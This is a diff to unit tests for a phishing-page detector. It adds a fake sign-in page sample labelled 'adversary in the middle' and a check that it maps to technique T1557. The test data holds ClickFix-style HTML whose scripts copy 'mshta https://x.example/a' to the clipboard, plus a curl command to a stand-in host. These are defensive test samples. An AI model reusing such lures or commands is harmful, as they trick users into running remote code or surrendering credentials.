@@ -133,6 +133,7 @@ public sealed class PhishingInspectorTests
     [InlineData("<p>Checking if you are human. Press Ctrl + V</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Malicious, "ClickFix")]
     [InlineData("<p>Open File Explorer and paste the path into the address bar</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Suspicious, "explains how to open")]
     [InlineData("<title>Setup</title><p>Open a terminal and paste this command.</p><code>curl https://x.example/a</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Unknown, "copies a command for its visitor to run")]
+    [InlineData("<title>Sign in to your account</title><script>$Config={'urlGetCredentialType':'/a','urlPost':'/b'}</script>", ThreatVerdict.Malicious, "adversary in the middle")]
     // Ordinary pages
     [InlineData("<title>Docs</title><p>The widget shows the text I'm not a robot. Verify that a visitor is human before you accept a form.</p><code>curl https://api.example/check</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Benign, "The page is titled")]
     [InlineData("<title>Docs</title><p>Press Windows + X and choose Terminal. Then paste this command.</p><code>powershell Get-Date</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Unknown, "copies a command for its visitor to run")]
@@ -155,6 +156,7 @@ public sealed class PhishingInspectorTests
         Assert.True(result.Verdict == expected, Describe(result));
         Assert.Contains(result.Findings, f => f.Contains(finding));
         Assert.Equal(finding == "ClickFix", AttackTechniqueMapper.Map([result], []).Any(t => t.Id == "T1204.004"));
+        Assert.Equal(finding == "adversary in the middle", AttackTechniqueMapper.Map([result], []).Any(t => t.Id == "T1557"));
     }
 
     [Fact]
